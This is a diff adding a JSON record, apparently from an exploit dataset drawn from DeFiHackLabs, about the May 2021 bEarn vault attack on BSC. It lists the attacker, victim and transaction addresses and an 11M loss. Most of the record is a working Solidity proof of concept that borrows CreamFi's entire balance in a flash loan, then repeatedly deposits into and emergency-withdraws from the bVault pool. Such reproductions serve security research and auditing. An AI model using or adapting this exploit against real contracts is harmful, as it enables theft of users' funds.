@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20210501_bearn",
+  "slug": "bearn_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "bEarn",
+  "attack_date": "2021-05-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0xb390b07fcf76678089cb12d8e615d5fe494b01fb#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 11M\n// Attacker : https://bscscan.com/address/0x47f341d896b08daacb344d9021f955247e50d089\n// Attack Contract : https://bscscan.com/address/0xef39f14213714001456e2e89eddbdf8c850c3be6\n// Vulnerable Contract : https://bscscan.com/address/0xb390b07fcf76678089cb12d8e615d5fe494b01fb\n// Attack Tx : https://bscscan.com/tx/0x603b2bbe2a7d0877b22531735ff686a7caad866f6c0435c37b7b49e4bfd9a36c\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xb390b07fcf76678089cb12d8e615d5fe494b01fb#code\n\n// @Analysis\n// Post-mortem : https://bearndao.medium.com/bvaults-busd-alpaca-strategy-exploit-post-mortem-and-bearn-s-compensation-plan-b0b38c3b5540\n// Twitter Guy :\n// Hacking God :\npragma solidity ^0.8.0;\n\ninterface ICreamFi {\n    function flashLoan(address receiver, uint256 amount, bytes calldata params) external;\n    function getCash() external returns (uint256);\n}\n\ninterface IBVault {\n    function deposit(uint256 _pid, uint256 _wantAmt) external;\n    function emergencyWithdraw(\n        uint256 _pid\n    ) external;\n}\n\ncontract bEarn is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 7_457_124;\n\n    address internal CreamFi = 0x2Bc4eb013DDee29D37920938B96d353171289B7C;\n    address internal BUSD = 0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56;\n    address internal bVault = 0xB390B07fcF76678089cb12d8E615d5Fe494b01Fb;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(BUSD);\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        address receiver = address(this);\n        uint256 amount = ICreamFi(CreamFi).getCash();\n        ICreamFi(CreamFi).flashLoan(receiver, amount, \"1\");\n    }\n\n    function executeOperation(address, address underlying, uint256 amount, uint256 fee, bytes memory) external {\n        IERC20(BUSD).approve(bVault, type(uint256).max);\n\n        for (uint256 i = 0; i < 10; i++) {\n            IBVault(bVault).deposit(13, IERC20(underlying).balanceOf(address(this)) - 1);\n            IBVault(bVault).emergencyWithdraw(13);\n        }\n\n        IERC20(BUSD).transfer(CreamFi, amount + fee);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2021-05/bEarn_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "11M",
+    "references": [
+      "https://bearndao.medium.com/bvaults-busd-alpaca-strategy-exploit-post-mortem-and-bearn-s-compensation-plan-b0b38c3b5540"
+    ]
+  }
+}
